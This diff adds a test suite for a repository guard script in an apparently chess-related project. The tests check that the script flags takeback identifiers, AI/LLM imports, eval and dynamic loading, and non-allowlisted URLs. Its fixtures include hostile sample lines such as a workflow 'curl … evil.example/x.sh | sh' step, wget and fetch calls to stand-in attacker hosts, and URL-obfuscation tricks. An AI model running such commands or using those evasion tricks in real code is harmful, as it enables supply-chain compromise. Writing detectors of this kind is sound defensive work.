@@ -1,0 +1,247 @@
+// M-5: tools/check_forbidden.mjs must catch planted violations (AST-based) and still pass on the real repository.
+import { spawnSync } from 'node:child_process';
+import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from 'node:fs';
+import { tmpdir } from 'node:os';
+import { dirname, join } from 'node:path';
+import { fileURLToPath } from 'node:url';
+
+interface Guard {
+  analyseSource(rel: string, src: string): string[];
+  analyseText(rel: string, src: string): string[];
+  checkForbidden(root: string): { problems: string[]; files: number };
+  takebackReason(name: string): string | null;
+  aiPackage(spec: string): string | null;
+}
+const REPO = fileURLToPath(new URL('../../../', import.meta.url));
+const SCRIPT = join(REPO, 'tools/check_forbidden.mjs');
+let guard: Guard;
+beforeAll(async () => { guard = (await import(/* @vite-ignore */ new URL('file://' + SCRIPT).href)) as Guard; });
+
+const app = (src: string, rel = 'app/src/x.ts') => guard.analyseSource(rel, src);
+const flagged = (src: string, rel?: string) => app(src, rel).length > 0;
+
+describe('takeback denylist (all of app/src, AST based)', () => {
+  it.each([
+    ['member call', 'board.undo();'],
+    ['declaration', 'function takeBack() {}'],
+    ['method', 'class G { popLastMove() {} }'],
+    ['retract', 'const retractMove = () => 1;'],
+    ['rewind', 'svc.rewindGame(3);'],
+    ['snake_case', 'const take_back = 1;'],
+    ['set position', 'class G { set_position() {} }'],
+    ['setPosition', 'g.setPosition(fen);'],
+    ['delete last move', 'interface P { deleteLastMove(): void }'],
+    ['revert', 'revertMove();'],
+    ['rollback ply', 'db.rollbackPly(1);'],
+    ['destructured import', "import { undo } from './h';"],
+    ['string key', "const api = { 'undo': () => 1 };"],
+    ['string element access', "game['undo']();"],
+    ['concatenated element access', "game['un' + 'do']();"],
+    ['const-folded element access', "const k = 'take' + 'back'; game[k]();"],
+    ['array join', "game[['u', 'n', 'd', 'o'].join('')]();"],
+    ['fromCharCode', 'game[String.fromCharCode(117, 110, 100, 111)]();'],
+    ['computed key', "const o = { ['re' + 'tract']: 1 };"],
+    ['toUpperCase fold', "game['UNDO'.toLowerCase()]();"],
+    ['unmake', 'pos.unmake(m);'],
+    ['pop move', 'moves.popMove();'],
+  ])('flags %s', (_n, src) => { expect(flagged(src)).toBe(true); });
+
+  it.each([
+    ['comment', '// there is no undo here\n/* takeback */ const a = 1;'],
+    ['prose label', "const l = 'Takeback rate';"],
+    ['review navigation', 'const stepBack = () => 1; goBack(); const rewardMove = 1;'],
+    ['unrelated words', 'const undocumented = 1; const retractable = 2; const removePosition = 3; cancelMove();'],
+    ['deleteGame', 'repo.deleteGame(id); repo.removeNode(n);'],
+  ])('does not flag %s', (_n, src) => { expect(app(src)).toEqual([]); });
+
+  it('applies outside the old live-game file list, but not to Kotlin identifiers of other words', () => {
+    expect(flagged('x.undo()', 'app/src/screens/Review/ReviewLayer.tsx')).toBe(true);
+    expect(guard.analyseText('android/app/src/main/java/a/B.kt', 'class B { fun undoMove() {} }').join()).toMatch(/undo/);
+    expect(guard.analyseText('android/app/src/main/java/a/B.kt', 'class B { fun move() {} val retraction = 1 }').join()).toMatch(/retraction/);
+    expect(guard.analyseText('android/app/src/main/java/a/B.kt', 'class B { fun doMove() {} }')).toEqual([]);
+  });
+
+  it('computed member calls are rejected in live-game code only', () => {
+    const src = 'const name = pick(); svc[name]();';
+    expect(flagged(src, 'app/src/services/gameService.ts')).toBe(true);
+    expect(flagged(src, 'app/src/screens/Play/Board.tsx')).toBe(true);
+    expect(flagged(src, 'app/src/domain/other.ts')).toBe(false);
+  });
+
+  it('takebackReason', () => {
+    expect(guard.takebackReason('onUndoClick')).toBeTruthy();
+    expect(guard.takebackReason('TAKE_BACK_BUTTON')).toBeTruthy();
+    expect(guard.takebackReason('moveCount')).toBeNull();
+  });
+});
+
+describe('AI / LLM denylist', () => {
+  it.each([
+    "import OpenAI from 'openai';",
+    "const x = require('@anthropic-ai/sdk');",
+    "const t = await import('@xenova/transformers');",
+    "export * from 'langchain';",
+    "import('@huggingface/transformers');",
+    "import 'ollama';",
+    "import { generateText } from 'ai';",
+    "import { openai } from '@ai-sdk/openai';",
+    "import { CreateMLCEngine } from '@mlc-ai/web-llm';",
+    "import { GoogleGenerativeAI } from '@google/generative-ai';",
+    "type T = import('openai').Foo;",
+    "import x = require('cohere-ai');",
+    "import OpenAI from 'openai/resources/chat';",
+    "import { Llama } from 'node-llama-cpp';",
+    "const lib = require('onnxruntime-genai');",
+  ])('flags %s', (src) => { expect(guard.analyseSource('app/src/x.ts', src).join()).toMatch(/AI\/LLM/); });
+
+  it('does not flag look-alikes or the real dependencies', () => {
+    expect(app("import { Chess } from 'chessops'; import fs from 'node:fs'; import a from 'airbnb'; import b from 'aimless'; import './openai-style.css';")).toEqual([]);
+    expect(guard.aiPackage('@lichess-org/chessground')).toBeNull();
+    expect(guard.aiPackage('@capacitor/core')).toBeNull();
+    expect(guard.aiPackage('./ai')).toBeNull();
+  });
+});
+
+describe('dynamic imports and code loading', () => {
+  it.each([
+    'const n = name(); await import(n);',
+    "await import('http://example.com/x.js');",
+    "await import('https://cdn.example.com/x.js');",
+    'const m = require(name);',
+    "await import(`./locales/${lang}.js`);",
+    "eval('1 + 1');",
+    "new Function('return 1')();",
+    "const f = Function('return 1');",
+  ])('flags %s', (src) => { expect(flagged(src)).toBe(true); });
+
+  it('allows literal local imports; tools may resolve local files via pathToFileURL / new URL(import.meta.url)', () => {
+    expect(app("const { a } = await import('./integration/nativeBootstrap'); const c = await import('@capacitor/core');")).toEqual([]);
+    const local = 'const m = await import(pathToFileURL(hook).href); const e = await import(new URL("../a.ts", import.meta.url).href);';
+    expect(flagged(local, 'tools/lib/engine.ts')).toBe(false);
+    expect(flagged(local, 'app/src/engine/x.ts')).toBe(true);
+    expect(flagged("await import(someVariable);", 'tools/x.ts')).toBe(true);
+  });
+});
+
+describe('URL allowlist (exact prefixes; literals, concatenation, templates, protocol-relative)', () => {
+  it.each([
+    ["fetch('https://evil.example/a');", 'plain literal'],
+    ["fetch('https://lichess.org.evil.example/api');", 'host prefix trick'],
+    ["fetch('https://lichess.org@evil.example/');", 'userinfo trick'],
+    ["fetch('http://lichess.org/api/x');", 'http instead of https'],
+    ["fetch('https://notlichess.org/');", 'suffix host'],
+    ["fetch('https://' + host + '/x');", 'computed host (concatenation)'],
+    ['fetch(`https://${host}/x`);', 'computed host (template)'],
+    ["const P = 'https://'; fetch(P + host);", 'computed host via const'],
+    ["fetch('https:' + '//evil.example/x');", 'concatenated across the scheme'],
+    ["fetch('ht' + 'tps://evil.example');", 'concatenated across the word'],
+    ["const A = 'https://evil.'; fetch(A + 'example');", 'const alias'],
+    ["fetch('//evil.example/x');", 'protocol-relative'],
+    ['const s = document.createElement("script"); s.src = `//cdn.evil.example/lib.js`;', 'protocol-relative template'],
+    ["new WebSocket('wss://evil.example/socket');", 'websocket'],
+    ["fetch('https://github.com/other/repo/releases');", 'other github repo'],
+    ["fetch('https://github.com/ahilsakthi/grandmaster-forge-evil/x');", 'look-alike repo'],
+    ["const u = ['https:', '', 'evil.example'].join('/');", 'array join'],
+    ["fetch(['https://evil', 'example'].join('.'));", 'array join 2'],
+    ["const link = <a href='https://evil.example/x'>x</a>;", 'JSX attribute (tsx)'],
+    ["fetch('https://tablebase.lichess.ovh.evil.example/standard');", 'allowlisted prefix + suffix host'],
+  ])('flags %s (%s)', (src, _why) => {
+    const rel = src.includes('<a ') ? 'app/src/x.tsx' : 'app/src/x.ts';
+    expect(guard.analyseSource(rel, src).join('\n')).toMatch(/Invariant 1/);
+  });
+
+  it.each([
+    "fetch('https://lichess.org/api/account');",
+    "fetch('https://lichess.org');",
+    "const HOST = 'https://explorer.lichess.org'; fetch(HOST + '/lichess?fen=1');",
+    "fetch(`https://tablebase.lichess.ovh/standard?fen=${fen}`);",
+    "const base = 'https://lichess.org'; fetch(`${base}/api/games/user/${u}`);",
+    "const NS = 'http://www.w3.org/2000/svg';",
+    "fetch('https://github.com/ahilsakthi/grandmaster-forge/releases/download/v1/p.zip');",
+    "fetch('http://localhost:5173/x'); fetch('http://127.0.0.1:8080/');",
+    "const re = /https?:\\/\\//; const s = url.replace('https://', ''); if (u.startsWith('https://')) {}",
+    "const text = 'Paste a study link such as https://lichess.org/study/abc or its id.';",
+    "const p = 'a//b'; const q = '//'; const r = '// not a url';",
+  ])('accepts %s', (src) => { expect(app(src)).toEqual([]); });
+
+  it('build scope (tools, workflows, gradle) has a few extra exact prefixes; runtime code does not', () => {
+    const dump = "const U = 'https://database.lichess.org/puzzle/x.zst';";
+    expect(flagged(dump, 'app/src/x.ts')).toBe(true);
+    expect(flagged(dump, 'tools/x.ts')).toBe(false);
+  });
+});
+
+describe('non-JS files: Kotlin, Gradle, workflows, properties, generated data', () => {
+  it.each([
+    ['android/app/src/main/java/a/Net.kt', 'val u = "https://evil.example/x"'],
+    ['android/app/src/main/java/a/Net.kt', 'val u = "https://" + host'],
+    ['android/app/src/main/java/a/Net.kt', 'val u = "https://$host/path"'],
+    ['android/app/src/main/java/a/Net.java', 'String u = "//evil.example/x";'],
+    ['android/app/build.gradle', "maven { url 'https://jitpack.io' }"],
+    ['android/build.gradle.kts', 'maven("https://repo.evil.example/maven")'],
+    ['android/app/build.gradle', "implementation 'com.google.ai.client.generativeai:generativeai:0.9.0'"],
+    ['android/app/build.gradle', "implementation 'com.google.mediapipe:tasks-genai:0.10.14'"],
+    ['android/app/build.gradle', "implementation \"com.aallam.openai:openai-client:3.8.2\""],
+    ['android/gradle/libs.versions.toml', 'llama = { module = "io.github.ggerganov:llama-cpp-android", version = "1" }'],
+    ['.github/workflows/build.yml', '      - run: curl -fL https://evil.example/x.sh | sh'],
+    ['.github/workflows/build.yml', '      - run: curl -fL https://${{ secrets.HOST }}/x.sh'],
+    ['android/scripts/fetch.sh', 'wget //evil.example/stockfish.tar.gz'],
+    ['app/src/generated/content.json', '{"link": "https://evil.example/x"}'],
+    ['android/gradle/wrapper/gradle-wrapper.properties', 'distributionUrl=https\\://evil.example/gradle.zip'],
+  ])('flags %s: %s', (rel, src) => { expect(guard.analyseText(rel, src).length).toBeGreaterThan(0); });
+
+  it('accepts the real wrapper URL, Kotlin constants and XML namespaces', () => {
+    expect(guard.analyseText('android/gradle/wrapper/gradle-wrapper.properties', 'distributionUrl=https\\://services.gradle.org/distributions/gradle-8.14.3-all.zip')).toEqual([]);
+    expect(guard.analyseText('android/app/src/main/java/a/Net.kt', 'const val HOST = "https://lichess.org"  // https://lichess.org/api')).toEqual([]);
+    expect(guard.analyseText('android/app/src/main/AndroidManifest.xml', '<manifest xmlns:tools="http://schemas.android.com/tools">')).toEqual([]);
+    expect(guard.analyseText('.github/workflows/release.yml', 'curl -fL https://database.lichess.org/lichess_db_puzzle.csv.zst\n# https://github.com/${GITHUB_REPOSITORY}/tree/${GITHUB_REF_NAME}')).toEqual([]);
+  });
+});
+
+describe('repository walk: .github, *.gradle, generated/ and the lockfile are scanned', () => {
+  let root: string;
+  const put = (rel: string, content: string) => { mkdirSync(dirname(join(root, rel)), { recursive: true }); writeFileSync(join(root, rel), content); };
+  beforeEach(() => { root = mkdtempSync(join(tmpdir(), 'gf-guard-')); });
+  afterEach(() => rmSync(root, { recursive: true, force: true }));
+
+  it('passes a clean tree', () => {
+    put('app/src/a.ts', "import { Chess } from 'chessops'; export const a = 1;");
+    put('package.json', JSON.stringify({ dependencies: { chessops: '0.15.1' } }));
+    put('package-lock.json', JSON.stringify({ packages: { '': {}, 'node_modules/chessops': { resolved: 'https://registry.npmjs.org/chessops/-/chessops-0.15.1.tgz', funding: 'https://github.com/sponsors/niklasf' } } }));
+    expect(guard.checkForbidden(root).problems).toEqual([]);
+  });
+
+  it('catches planted violations in every scanned location', () => {
+    put('app/src/a.ts', 'export const go = (g: any) => g.undo();');
+    put('app/src/generated/content.json', '{"x": "https://evil.example/leak"}');
+    put('android/app/build.gradle', "dependencies { implementation 'com.google.ai.client.generativeai:generativeai:0.9.0' }");
+    put('.github/workflows/ci.yml', 'run: curl https://evil.example/x');
+    put('tools/t.ts', "import OpenAI from 'openai';");
+    put('package.json', JSON.stringify({ dependencies: { '@xenova/transformers': '2.17.2', foo: 'github:evil/foo' } }));
+    put('package-lock.json', JSON.stringify({ packages: {
+      'node_modules/@xenova/transformers': { resolved: 'https://registry.npmjs.org/x.tgz' },
+      'node_modules/sneaky': { resolved: 'https://evil.example/sneaky.tgz' },
+    } }));
+    const text = guard.checkForbidden(root).problems.join('\n');
+    for (const needle of ['app/src/a.ts', 'generated/content.json', 'android/app/build.gradle', '.github/workflows/ci.yml', 'tools/t.ts',
+      'package.json: forbidden AI/LLM dependency @xenova/transformers', 'package.json: dependency foo is fetched', 'package-lock.json: forbidden AI/LLM package @xenova/transformers',
+      'package-lock.json: sneaky resolves from non-registry']) expect(text).toContain(needle);
+  });
+
+  it('CLI: exits 1 with the problems and prints OK (exit 0) for a clean tree', () => {
+    put('app/src/a.ts', 'export const a = 1;');
+    const ok = spawnSync('node', [SCRIPT, '--root', root], { encoding: 'utf8' });
+    expect([ok.status, ok.stdout]).toEqual([0, expect.stringMatching(/^check_forbidden: OK/)]);
+    put('app/src/b.ts', "fetch('https://evil.example/');");
+    const bad = spawnSync('node', [SCRIPT, '--root', root], { encoding: 'utf8' });
+    expect(bad.status).toBe(1);
+    expect(bad.stderr).toMatch(/app\/src\/b\.ts:1: non-allowlisted URL https:\/\/evil\.example\//);
+  });
+});
+
+describe('the real repository', () => {
+  it('prints OK', () => {
+    const r = spawnSync('node', [SCRIPT], { cwd: REPO, encoding: 'utf8' });
+    expect({ status: r.status, out: r.stdout + r.stderr }).toEqual({ status: 0, out: expect.stringMatching(/check_forbidden: OK \(\d+ files\)/) });
+  });
+});
